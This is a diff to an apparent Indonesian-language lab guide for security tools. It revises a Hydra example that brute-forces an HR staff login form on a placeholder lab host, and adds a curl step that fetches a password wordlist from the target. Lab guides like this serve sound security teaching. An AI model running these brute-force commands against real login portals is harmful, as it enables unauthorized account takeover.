@@ -211,9 +211,15 @@ ffuf -u http://<IP-HOST>:8002/FUZZ -w wordlists/endpoints.txt -e .json,.bak,.old
 ### 3. Hydra (Lab 03)
 
 ```bash
-# Brute-force form HTTP POST portal staf HR
+# Brute-force form HTTP POST portal staf HR (jalankan dari folder root repo,
+# tempat wordlists/passwords.txt berada)
 hydra -l hr.director -P wordlists/passwords.txt <IP-HOST> -s 8003 http-post-form \
-  "/login:username=^USER^&password=^PASS^:Kata sandi keliru"
+  "/login:username=^USER^&password=^PASS^:Login gagal"
+
+# Belum punya wordlist di mesin Anda? Ambil dari target terlebih dahulu
+curl -O http://<IP-HOST>:8003/wordlists/passwords.txt
+hydra -l hr.director -P passwords.txt <IP-HOST> -s 8003 http-post-form \
+  "/login:username=^USER^&password=^PASS^:Login gagal"
 ```
 
 ### 4. Nikto (Lab 04)
